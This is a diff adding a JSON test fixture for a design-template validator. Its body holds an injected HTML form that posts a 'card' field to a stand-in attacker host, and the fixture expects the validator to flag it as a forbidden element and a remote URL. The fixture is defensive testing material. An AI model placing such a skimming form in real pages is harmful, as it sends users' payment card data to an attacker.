@@ -1,0 +1,16 @@
+{
+  "kind": "design",
+  "content": {
+    "design": {
+      "includes": "<style>body{font-family:Arial}</style>",
+      "header": "",
+      "body": "<form action=\"https://evil.example\"><input name=\"card\"></form>",
+      "footer": ""
+    }
+  },
+  "errors": [
+    "forbidden_element",
+    "remote_url"
+  ],
+  "flags": []
+}
